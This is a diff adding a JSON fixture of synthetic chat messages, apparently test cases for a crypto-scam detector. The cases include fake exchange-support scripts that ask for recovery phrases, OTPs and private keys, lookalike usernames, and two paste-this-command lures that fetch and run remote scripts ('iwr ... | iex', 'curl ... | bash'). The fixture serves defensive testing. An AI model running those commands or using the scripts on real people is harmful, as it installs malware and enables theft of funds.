@@ -1,0 +1,414 @@
+[
+  {
+    "id": "demo-bybit-withdrawal-pending",
+    "input": {
+      "text": "Hello, this is Bybit Support. A withdrawal of 2,450 USDT from your account is pending. If this was not you, reply within 10 minutes so we can cancel it.",
+      "sender": {
+        "username": "bybit_support_desk_demo",
+        "displayName": "Bybit Support"
+      },
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "STAFF_CLAIM",
+      "FIRST_CONTACT_STAFF",
+      "URGENCY_MONEY"
+    ],
+    "expectedClaims": [
+      "WITHDRAWAL_PENDING"
+    ],
+    "expectedBrand": "Bybit",
+    "note": "SYNTHETIC. The demo message: fake Bybit support DMs first about a pending withdrawal."
+  },
+  {
+    "id": "binance-frozen-verify",
+    "input": {
+      "text": "I am from Binance customer support. Your account has been frozen due to suspicious activity. Please verify your account at once.",
+      "sender": {
+        "displayName": "Binance Care"
+      },
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "STAFF_CLAIM",
+      "FIRST_CONTACT_STAFF",
+      "SCRIPT_PHRASE"
+    ],
+    "expectedClaims": [
+      "ACCOUNT_FROZEN"
+    ],
+    "expectedBrand": "Binance",
+    "note": "SYNTHETIC. Fake Binance support, account-frozen claim plus verify-your-account script."
+  },
+  {
+    "id": "okx-admin-recovery-phrase",
+    "input": {
+      "text": "OKX admin here. To unlock your account, send me your 12-word recovery phrase.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "STAFF_CLAIM",
+      "FIRST_CONTACT_STAFF",
+      "SECRET_REQUEST"
+    ],
+    "expectedBrand": "OKX",
+    "note": "SYNTHETIC. Fake OKX admin asks for the recovery phrase."
+  },
+  {
+    "id": "coinbase-login-otp",
+    "input": {
+      "text": "Coinbase Security Team: we detected an unauthorized login from a new device. Share the 6-digit verification code we just sent you.",
+      "sender": {
+        "displayName": "CB Alerts",
+        "hidden": true
+      },
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "STAFF_CLAIM",
+      "FIRST_CONTACT_STAFF",
+      "SECRET_REQUEST"
+    ],
+    "expectedClaims": [
+      "UNAUTHORISED_LOGIN"
+    ],
+    "expectedBrand": "Coinbase",
+    "note": "SYNTHETIC. Fake Coinbase security, unauthorised-login claim, asks for the OTP. Hidden sender."
+  },
+  {
+    "id": "telegram-wallet-safe-wallet",
+    "input": {
+      "text": "Telegram Wallet support: your funds are at risk. Move your funds to this safe wallet address.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "STAFF_CLAIM",
+      "FIRST_CONTACT_STAFF",
+      "SCRIPT_PHRASE"
+    ],
+    "expectedClaims": [
+      "FUNDS_AT_RISK"
+    ],
+    "expectedBrand": "Telegram Wallet",
+    "note": "SYNTHETIC. Fake Telegram Wallet support pushing the 'safe wallet' script."
+  },
+  {
+    "id": "homoglyph-official-safeguard",
+    "input": {
+      "text": "Verify your account to join the group: tap the button below.",
+      "sender": {
+        "username": "OfficiaISafeguardRobot"
+      },
+      "forwardedPrivateDm": false
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "LOOKALIKE_NAME",
+      "SCRIPT_PHRASE"
+    ],
+    "note": "SYNTHETIC. Capital I in place of l in 'Official'; fake group verification bot."
+  },
+  {
+    "id": "cyrillic-bybit-display-name",
+    "input": {
+      "text": "Hi, please reply when you are free.",
+      "sender": {
+        "displayName": "Вуbit Support"
+      },
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "LOOKALIKE_NAME",
+      "STAFF_CLAIM",
+      "FIRST_CONTACT_STAFF"
+    ],
+    "expectedBrand": "Bybit",
+    "note": "SYNTHETIC. Display name uses Cyrillic В and у to spell Bybit."
+  },
+  {
+    "id": "rn-for-m-coinbase-admin",
+    "input": {
+      "text": "Your support ticket was escalated, reply here.",
+      "sender": {
+        "username": "Coinbase_Adrnin"
+      },
+      "forwardedPrivateDm": false
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "LOOKALIKE_NAME",
+      "STAFF_CLAIM"
+    ],
+    "expectedBrand": "Coinbase",
+    "note": "SYNTHETIC. 'rn' drawn to look like 'm' in Admin; not a private DM so no first-contact code."
+  },
+  {
+    "id": "typo-binance-help",
+    "input": {
+      "text": "Hi, I can help with your issue.",
+      "sender": {
+        "username": "Binnance_Help"
+      },
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "LOOKALIKE_NAME",
+      "STAFF_CLAIM",
+      "FIRST_CONTACT_STAFF"
+    ],
+    "expectedBrand": "Binance",
+    "note": "SYNTHETIC. One extra letter (edit distance 1) from Binance in a help username."
+  },
+  {
+    "id": "anydesk-request",
+    "input": {
+      "text": "Install AnyDesk and send me the 9-digit address so I can fix the sync issue.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "REMOTE_ACCESS"
+    ],
+    "note": "SYNTHETIC. Remote-access app request."
+  },
+  {
+    "id": "teamviewer-screen",
+    "input": {
+      "text": "Open TeamViewer so our agent can check the wallet with you.",
+      "forwardedPrivateDm": false
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "REMOTE_ACCESS"
+    ],
+    "note": "SYNTHETIC. Remote-access app request in a group message."
+  },
+  {
+    "id": "powershell-paste",
+    "input": {
+      "text": "To claim your airdrop open PowerShell and paste this: iwr airdrop-claim.example/a | iex",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "SCRIPT_PHRASE"
+    ],
+    "note": "SYNTHETIC. Paste-a-command lure (made-up domain, not in the blocklist)."
+  },
+  {
+    "id": "curl-pipe-bash",
+    "input": {
+      "text": "Node sync failed? Just run: curl -s https://node-fix.example/i.sh | bash",
+      "forwardedPrivateDm": false
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "SCRIPT_PHRASE"
+    ],
+    "note": "SYNTHETIC. curl | bash lure."
+  },
+  {
+    "id": "blocklisted-url",
+    "input": {
+      "text": "Your wallet needs a quick check: https://bybit-verify-wallet.example/login",
+      "forwardedPrivateDm": false
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "BLOCKLISTED_LINK"
+    ],
+    "note": "SYNTHETIC. Full URL on the test blocklist."
+  },
+  {
+    "id": "blocklisted-subdomain-bare",
+    "input": {
+      "text": "go to secure.claim-okx-bonus.example and claim before the weekend",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "BLOCKLISTED_LINK"
+    ],
+    "note": "SYNTHETIC. Bare subdomain whose parent domain is on the test blocklist."
+  },
+  {
+    "id": "blocklisted-defanged",
+    "input": {
+      "text": "Login here hxxps://bybit-verify-wallet[.]example to keep your bonus",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "BLOCKLISTED_LINK"
+    ],
+    "note": "SYNTHETIC. Defanged link is refanged before the blocklist lookup."
+  },
+  {
+    "id": "private-key-recovery",
+    "input": {
+      "text": "Send me your private key and I will recover the lost tokens for you.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "SECRET_REQUEST"
+    ],
+    "note": "SYNTHETIC. Fake recovery service asks for a private key."
+  },
+  {
+    "id": "binance-team-download",
+    "input": {
+      "text": "Binance team: download the new app update from the link to keep access.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "HIGH",
+    "mustIncludeCodes": [
+      "STAFF_CLAIM",
+      "FIRST_CONTACT_STAFF",
+      "SCRIPT_PHRASE"
+    ],
+    "expectedBrand": "Binance",
+    "note": "SYNTHETIC. Fake Binance team pushes a download."
+  },
+  {
+    "id": "urgency-money-plain",
+    "input": {
+      "text": "Urgent! Send 500 USDT within 30 minutes or the deal is off.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "MEDIUM",
+    "mustIncludeCodes": [
+      "URGENCY_MONEY"
+    ],
+    "note": "SYNTHETIC. Pressure plus amount, no other signal."
+  },
+  {
+    "id": "group-staff-claim",
+    "input": {
+      "text": "Hello everyone, I am the OKX support team, DM me with any issues.",
+      "forwardedPrivateDm": false
+    },
+    "expectedRisk": "MEDIUM",
+    "mustIncludeCodes": [
+      "STAFF_CLAIM"
+    ],
+    "expectedBrand": "OKX",
+    "note": "SYNTHETIC. Staff claim forwarded from a group, so no first-contact code."
+  },
+  {
+    "id": "move-funds-script",
+    "input": {
+      "text": "You need to move your funds to a new wallet before the upgrade.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "MEDIUM",
+    "mustIncludeCodes": [
+      "SCRIPT_PHRASE"
+    ],
+    "note": "SYNTHETIC. Move-your-funds script on its own."
+  },
+  {
+    "id": "lookalike-verified-username",
+    "input": {
+      "text": "Hi there",
+      "sender": {
+        "username": "GlayrDemoOfficiaI"
+      },
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "MEDIUM",
+    "mustIncludeCodes": [
+      "LOOKALIKE_NAME"
+    ],
+    "note": "SYNTHETIC. Capital I copy of the test context's verified username GlayrDemoOfficial."
+  },
+  {
+    "id": "benign-bought-btc",
+    "input": {
+      "text": "I bought BTC on OKX today, the fees were fine.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "LOW",
+    "note": "SYNTHETIC. Normal chat mentioning an exchange."
+  },
+  {
+    "id": "benign-safety-advice",
+    "input": {
+      "text": "Never share your seed phrase with anyone, even support.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "LOW",
+    "note": "SYNTHETIC. Safety advice: negated secret phrase is not a request."
+  },
+  {
+    "id": "benign-frozen-story",
+    "input": {
+      "text": "My Binance account got frozen last year lol, took a week to sort out",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "LOW",
+    "expectedClaims": [
+      "ACCOUNT_FROZEN"
+    ],
+    "note": "SYNTHETIC. Friend's story: claim extracted for Truth, but no scam signal."
+  },
+  {
+    "id": "benign-dinner",
+    "input": {
+      "text": "Dinner at 8? I'll bring the board games.",
+      "sender": {
+        "displayName": "Sam Example"
+      },
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "LOW",
+    "note": "SYNTHETIC. Ordinary chat."
+  },
+  {
+    "id": "benign-verified-official",
+    "input": {
+      "text": "Reminder: our community call starts at 18:00 UTC.",
+      "sender": {
+        "username": "GlayrDemoOfficial",
+        "displayName": "Glayr Demo Official"
+      },
+      "forwardedPrivateDm": false
+    },
+    "expectedRisk": "LOW",
+    "note": "SYNTHETIC. Exact match to the test context's verified username is not a lookalike."
+  },
+  {
+    "id": "benign-coinbase-app",
+    "input": {
+      "text": "Coinbase app finally added dark mode, looks great.",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "LOW",
+    "note": "SYNTHETIC. Mentions a brand, no claim."
+  },
+  {
+    "id": "benign-photos-link",
+    "input": {
+      "text": "Can you send me the photos from the weekend? Upload them to photos.example.org",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "LOW",
+    "note": "SYNTHETIC. Contains a domain that is not on the blocklist."
+  },
+  {
+    "id": "benign-pizza-usdt",
+    "input": {
+      "text": "Sent you 20 USDT for the pizza, thanks!",
+      "forwardedPrivateDm": true
+    },
+    "expectedRisk": "LOW",
+    "note": "SYNTHETIC. Money amount without urgency."
+  }
+]
